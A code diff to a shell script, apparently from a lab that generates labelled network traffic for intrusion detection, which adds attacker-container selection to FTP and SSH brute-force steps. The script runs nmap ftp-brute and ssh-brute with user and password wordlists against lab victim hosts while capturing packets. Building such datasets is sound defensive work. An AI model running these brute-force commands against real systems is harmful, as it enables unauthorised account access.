@@ -16,17 +16,18 @@ prefix="$1"
 ftp_victim=10.10.10.11
 ssh_victim=10.10.10.10
 init_capture
+pick_attacker
 
 echo "== FTP-Patator: ftp-brute over $(wc -l < attacks/wordlists/users.txt) users x $(wc -l < attacks/wordlists/passwords.txt) passwords =="
 start_capture "${prefix}_ftp_patator"
-$compose exec -T attacker nmap -p21 --script ftp-brute \
+$compose exec -T "$attacker" nmap -p21 --script ftp-brute \
   --script-args "userdb=/wordlists/users.txt,passdb=/wordlists/passwords.txt,ftp-brute.timeout=4s" \
   --script-timeout 180s "$ftp_victim" || true
 stop_capture "${prefix}_ftp_patator"
 
 echo "== SSH-Patator: ssh-brute over $(wc -l < attacks/wordlists/users.txt) users x $(wc -l < attacks/wordlists/passwords.txt) passwords =="
 start_capture "${prefix}_ssh_patator"
-$compose exec -T attacker nmap -p22 --script ssh-brute \
+$compose exec -T "$attacker" nmap -p22 --script ssh-brute \
   --script-args "userdb=/wordlists/users.txt,passdb=/wordlists/passwords.txt,ssh-brute.timeout=4s" \
   --script-timeout 180s "$ssh_victim" || true
 stop_capture "${prefix}_ssh_patator"
